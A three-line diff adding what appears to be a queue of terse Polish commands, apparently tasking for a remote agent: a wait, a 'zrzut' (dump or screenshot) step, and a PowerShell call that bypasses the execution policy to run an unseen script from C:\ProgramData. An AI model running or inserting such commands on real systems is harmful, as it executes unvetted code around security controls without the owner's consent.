@@ -1,0 +1,3 @@
+spokoj 30
+zrzut
+ps powershell -ExecutionPolicy Bypass -File C:\ProgramData\kier\stan6.ps1
